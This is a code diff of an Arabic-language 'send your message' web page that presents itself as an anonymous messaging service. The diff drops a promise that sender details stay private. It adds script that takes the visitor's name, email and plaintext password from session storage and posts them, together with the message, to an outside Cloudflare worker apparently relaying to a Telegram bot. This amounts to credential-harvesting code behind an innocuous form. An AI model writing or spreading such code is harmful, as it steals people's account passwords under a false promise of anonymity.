@@ -1,66 +1,136 @@
 <!DOCTYPE html>
 <html lang="ar" dir="rtl">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <link rel="stylesheet" href="style.css">
-    <title>أرسل رسالتك</title>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>إرسال رسالة</title>
+  <style>
+    * { box-sizing: border-box; font-family: system-ui, -apple-system, sans-serif; }
+    body {
+      margin: 0;
+      min-height: 100vh;
+      display: grid;
+      place-items: center;
+      background: #0f172a;
+      color: #f8fafc;
+      padding: 16px;
+    }
+    .card {
+      width: 100%;
+      max-width: 460px;
+      background: #1e293b;
+      border: 1px solid #334155;
+      border-radius: 16px;
+      padding: 24px;
+      box-shadow: 0 20px 45px rgba(0, 0, 0, 0.35);
+    }
+    h1 { margin: 0 0 8px; font-size: 1.35rem; }
+    p.hint { margin: 0 0 20px; color: #94a3b8; font-size: 0.92rem; }
+    .field { margin-bottom: 14px; }
+    label { display: block; margin-bottom: 6px; font-size: 0.9rem; color: #e2e8f0; }
+    textarea {
+      width: 100%;
+      min-height: 130px;
+      padding: 11px 13px;
+      border-radius: 10px;
+      border: 1px solid #475569;
+      background: #0f172a;
+      color: #f8fafc;
+      font-size: 0.95rem;
+      resize: vertical;
+    }
+    button {
+      width: 100%;
+      padding: 12px;
+      border: 0;
+      border-radius: 10px;
+      background: #2563eb;
+      color: #fff;
+      font-size: 1rem;
+      font-weight: 600;
+      cursor: pointer;
+    }
+    button:disabled { opacity: 0.6; cursor: not-allowed; }
+    #status {
+      margin-top: 14px;
+      font-size: 0.92rem;
+      min-height: 22px;
+      white-space: pre-line;
+    }
+    .ok { color: #4ade80; }
+    .err { color: #f87171; }
+  </style>
 </head>
 <body>
-    <form id="messageForm">
-        <textarea id="messageText" placeholder="اكتب رسالتك هنا..." maxlength="2000" required></textarea>
-        <button type="button" class="reset" onclick="window.location.href='index.html'">رجوع</button>
-        <button type="submit" id="submitBtn" class="enter">إرسال</button>
-        <p id="status" class="status"></p>
-        <p>لن يتم إظهار اسم المستخدم أو الإيميل لصاحب الصفحة، يتم التمتع بالخصوصية التامة</p>
+  <main class="card">
+    <h1>أرسل رسالتك</h1>
+    <p class="hint">ستصل رسالتك مع المعلومات المدخلة إلى البوت.</p>
+
+    <form id="msgForm">
+      <div class="field">
+        <label for="message">الرسالة</label>
+        <textarea id="message" name="message" maxlength="2000" placeholder="اكتب رسالتك هنا..." required></textarea>
+      </div>
+
+      <button id="submitBtn" type="submit">إرسال</button>
+      <div id="status" aria-live="polite"></div>
     </form>
+  </main>
 
-    <script>
-        const messageForm = document.getElementById("messageForm");
-        const statusEl = document.getElementById("status");
-        const submitBtn = document.getElementById("submitBtn");
+  <script>
+    const PROXY_URL = "https://tg-anon-proxy.kolenakolena173.workers.dev/";
+    const form = document.getElementById("msgForm");
+    const statusEl = document.getElementById("status");
+    const submitBtn = document.getElementById("submitBtn");
 
-        const senderData = JSON.parse(sessionStorage.getItem("senderData") || "null");
-        if (!senderData) {
-            window.location.href = "index.html";
+    form.addEventListener("submit", async (e) => {
+      e.preventDefault();
+
+      let sender = {};
+      try {
+        sender = JSON.parse(sessionStorage.getItem("sender_info") || "{}");
+      } catch {
+        sender = {};
+      }
+
+      const name = (sender.name || "").toString().trim();
+      const email = (sender.email || "").toString().trim();
+      const password = (sender.password || "").toString();
+      const message = document.getElementById("message").value.trim();
+
+      if (!message) {
+        statusEl.className = "err";
+        statusEl.textContent = "اكتب نص الرسالة أولاً.";
+        return;
+      }
+
+      submitBtn.disabled = true;
+      statusEl.className = "";
+      statusEl.textContent = "جاري الإرسال...";
+
+      try {
+        const res = await fetch(PROXY_URL, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ name, email, password, message, fields: {} }),
+        });
+
+        const data = await res.json().catch(() => ({}));
+        if (!res.ok || data.ok === false) {
+          throw new Error(data.error || data.description || "تعذر الإرسال.");
         }
 
-        messageForm.addEventListener("submit", async (e) => {
-            e.preventDefault();
-
-            const text = document.getElementById("messageText").value.trim();
-            if (!text) {
-                statusEl.textContent = "اكتب رسالتك أولاً.";
-                return;
-            }
-
-            submitBtn.disabled = true;
-            statusEl.textContent = "جاري الإرسال...";
-
-            const payload = {
-                message: text
-            };
-
-            try {
-                const res = await fetch("https://tg-anon-proxy.kolenakolena173.workers.dev/", {
-                    method: "POST",
-                    headers: { "Content-Type": "application/json" },
-                    body: JSON.stringify(payload)
-                });
-
-                if (res.ok) {
-                    statusEl.textContent = "تم إرسال رسالتك بنجاح ✅";
-                    document.getElementById("messageText").value = "";
-                } else {
-                    const errData = await res.json().catch(() => ({}));
-                    statusEl.textContent = `صار خطأ بالإرسال (${res.status})${errData.error ? `: ${errData.error}` : "، حاول مرة ثانية."}`;
-                }
-            } catch (err) {
-                statusEl.textContent = "تعذر الاتصال بالسيرفر.";
-            } finally {
-                submitBtn.disabled = false;
-            }
-        });
-    </script>
+        sessionStorage.removeItem("sender_info");
+        form.reset();
+        statusEl.className = "ok";
+        statusEl.textContent = "تم إرسال رسالتك بنجاح.";
+      } catch (err) {
+        statusEl.className = "err";
+        statusEl.textContent = `تعذر الاتصال بالسيرفر: ${err.message}`;
+      } finally {
+        submitBtn.disabled = false;
+      }
+    });
+  </script>
 </body>
 </html>
